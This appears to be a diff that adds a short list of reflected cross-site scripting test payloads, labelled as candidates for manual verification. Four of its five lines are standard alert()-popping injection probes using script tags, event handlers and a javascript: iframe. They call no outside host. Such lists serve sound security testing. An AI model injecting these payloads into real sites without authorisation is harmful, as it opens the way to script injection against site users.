@@ -1,0 +1,6 @@
+# Reflected XSS payloads — context-aware manual verification candidates
+<script>alert(document.domain)</script>
+<img src=x onerror=alert(1)>
+<svg onload=alert(1)>
+<iframe src="javascript:alert(1)"></iframe>
+<textarea>alert(1)</textarea>
